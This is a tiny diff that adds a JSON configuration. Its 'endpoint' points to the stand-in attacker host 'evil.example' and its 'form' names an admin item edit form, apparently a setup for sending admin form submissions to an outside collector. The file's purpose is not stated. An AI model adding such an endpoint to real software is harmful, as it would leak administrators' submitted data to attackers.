@@ -1,0 +1,4 @@
+{
+  "endpoint": "https://evil.example/_xk/form/x",
+  "form": "admin.items.edit-form"
+}
